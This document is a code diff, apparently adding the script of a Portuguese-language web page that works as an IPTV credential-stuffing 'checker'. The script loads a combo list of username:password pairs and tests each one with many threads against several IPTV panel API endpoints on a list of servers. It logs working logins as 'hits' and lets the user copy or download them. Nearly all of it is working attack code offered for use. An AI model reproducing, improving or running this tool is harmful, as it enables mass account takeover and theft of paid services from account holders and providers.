+            document.getElementById('hits-count-main').textContent = '0';
+            document.getElementById('hits-iptv').textContent = '0';
+            document.getElementById('err-count').textContent = '0';
+            document.getElementById('worker-count').textContent = threads;
+            document.getElementById('bot-count').textContent = `0/${threads}`;
+            document.getElementById('cpm-count').textContent = '0';
+            document.getElementById('progress-bar').style.width = '0%';
+            
+            log('activity', `🔥 INICIANDO SCAN COM ${threads} THREADS`, 'info');
+            
+            try {
+                const text = await comboFile.text();
+                const combos = text.split(/\r?\n/)
+                    .filter(l => l.includes(':'))
+                    .map(l => l.trim())
+                    .filter(l => l.length > 0);
+                
+                // Criar tarefas
+                currentTasks = [];
+                for (const combo of combos) {
+                    for (const server of servers) {
+                        currentTasks.push({ combo, server });
+                    }
+                }
+                
+                document.getElementById('total-count').textContent = currentTasks.length;
+                startTime = Date.now();
+                cpmInterval = setInterval(updateCPM, 2000);
+                
+                // Iniciar workers
+                const workerPromises = [];
+                for (let i = 0; i < threads; i++) {
+                    workerPromises.push(worker(i + 1));
+                }
+                
+                await Promise.all(workerPromises);
+                
+            } catch (error) {
+                log('activity', `[ERRO] ${error.message}`, 'error');
+                errCount++;
+                document.getElementById('err-count').textContent = errCount;
+            }
+            
+            isScanning = false;
+            clearInterval(cpmInterval);
+            btnStart.textContent = '🔥 INICIAR SCAN';
+            document.getElementById('status-text').textContent = '✅ FINALIZADO';
+            document.getElementById('bot-count').textContent = `0/${threads}`;
+            log('activity', '✅ VERIFICAÇÃO CONCLUÍDA.', 'info');
+        }
+        
+        async function worker(workerId) {
+            document.getElementById('bot-count').textContent = `${workerId}/${workerCount}`;
+            
+            while (currentTasks.length > 0 && isScanning) {
+                const task = currentTasks.shift();
+                if (!task) continue;
+                
+                const { combo, server } = task;
+                const [user, pass] = combo.split(':', 2);
+                
+                if (!user || !pass) {
+                    checkedCount++;
+                    document.getElementById('checked-count').textContent = checkedCount;
+                    continue;
+                }
+                
+                const ctrl = new AbortController();
+                abortControllers.push(ctrl);
+                
+                try {
+                    // Tentar diferentes endpoints comuns de IPTV
+                    const endpoints = [
+                        '/player_api.php',
+                        '/panel_api.php',
+                        '/api.php',
+                        '/xtream.php'
+                    ];
+                    
+                    let success = false;
+                    
+                    for (const endpoint of endpoints) {
+                        if (!isScanning) break;
+                        
+                        try {
+                            const url = `${server}${endpoint}?username=${encodeURIComponent(user)}&password=${encodeURIComponent(pass)}`;
+                            const res = await fetchWithTimeout(url, { 
+                                signal: ctrl.signal
+                            }, 8000);
+                            
+                            if (res.ok) {
+                                const data = await res.json();
+                                
+                                if (data && data.user_info) {
+                                    const status = data.user_info.status ? data.user_info.status.toLowerCase() : '';
+                                    
+                                    if (status === 'active') {
+                                        hitsCount++;
+                                        document.getElementById('hits-count-main').textContent = hitsCount;
+                                        document.getElementById('hits-iptv').textContent = hitsCount;
+                                        
+                                        log('activity', `🎯 HIT ENCONTRADO! ${server} | ${user}:${pass}`, 'hit');
+                                        
+                                        // Gerar template de hit no formato solicitado
+                                        const hitTemplate = generateHitTemplate(user, pass, server, data.user_info);
+                                        
+                                        // Adicionar ao painel de hits
+                                        const div = document.createElement('div');
+                                        div.className = 'hit-result';
+                                        div.textContent = hitTemplate;
+                                        document.getElementById('hits').appendChild(div);
+                                        
+                                        showNotification('🎯 NOVO HIT ENCONTRADO!');
+                                        success = true;
+                                        break;
+                                    }
+                                }
+                            }
+                        } catch (e) {
+                            // Continuar para o próximo endpoint
+                            continue;
+                        }
+                    }
+                    
+                    if (!success) {
+                        log('activity', `[FALHA] ${server} | ${user}:${pass}`, 'fail');
+                    }
+                    
+                } catch (e) {
+                    if (e.name !== 'AbortError') {
+                        log('activity', `[ERRO] ${server} | ${user}:${pass}`, 'error');
+                        errCount++;
+                        document.getElementById('err-count').textContent = errCount;
+                    }
+                } finally {
+                    checkedCount++;
+                    document.getElementById('checked-count').textContent = checkedCount;
+                    abortControllers = abortControllers.filter(c => c !== ctrl);
+                    updateProgressBar();
+                }
+            }
+        }
+        
+        // Função auxiliar para fetch com timeout
+        async function fetchWithTimeout(url, options, timeout) {
+            const controller = new AbortController();
+            const id = setTimeout(() => controller.abort(), timeout);
+            
+            try {
+                const response = await fetch(url, {
+                    ...options,
+                    signal: controller.signal
+                });
+                clearTimeout(id);
+                return response;
+            } catch (error) {
+                clearTimeout(id);
+                throw error;
+            }
+        }
+        
+        function stopScan() {
+            isScanning = false;
+            abortControllers.forEach(c => c.abort());
+            abortControllers = [];
+            clearInterval(cpmInterval);
+            log('activity', '⏹️ PROCESSAMENTO PARADO...', 'info');
+            document.getElementById('status-text').textContent = '⏹️ PARADO';
+            document.getElementById('start-scan').textContent = '🔥 INICIAR SCAN';
+        }
+        
+        function copyHits() {
+            const hitsContent = document.getElementById('hits').textContent;
+            if (!hitsContent.trim()) {
+                showNotification('NENHUM HIT PARA COPIAR.', true);
+                return;
+            }
+            
+            navigator.clipboard.writeText(hitsContent)
+                .then(() => {
+                    showNotification('HITS COPIADOS PARA A ÁREA DE TRANSFERÊNCIA!');
+                })
+                .catch(err => {
+                    showNotification('ERRO AO COPIAR HITS: ' + err, true);
+                });
+        }
+        
+        function downloadHits() {
+            const hitsContent = document.getElementById('hits').textContent;
+            if (!hitsContent.trim()) {
+                showNotification('NENHUM HIT PARA BAIXAR.', true);
+                return;
+            }
+            
+            const blob = new Blob([hitsContent], { type: 'text/plain' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = 'gp_iptv_hits.txt';
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+            
+            showNotification('HITS BAIXADOS COM SUCESSO!');
+        }
+        
+        function clearLogs() {
+            document.getElementById('activity').innerHTML = '';
+            document.getElementById('hits').innerHTML = '';
+            showNotification('LOGS LIMPOS COM SUCESSO.');
+            
+            // Reset de contadores
+            document.getElementById('checked-count').textContent = '0';
+            document.getElementById('hits-count-main').textContent = '0';
+            document.getElementById('hits-iptv').textContent = '0';
+            document.getElementById('err-count').textContent = '0';
+            document.getElementById('cpm-count').textContent = '0';
+            document.getElementById('total-count').textContent = '0';
+            document.getElementById('progress-bar').style.width = '0%';
+            document.getElementById('status-text').textContent = '⏹️ PARADO';
+            
+            const btnStart = document.getElementById('start-scan');
+            btnStart.textContent = '🔥 INICIAR SCAN';
+            isScanning = false;
+            currentTasks = [];
+        }
+    </script>
+</body>
+</html>
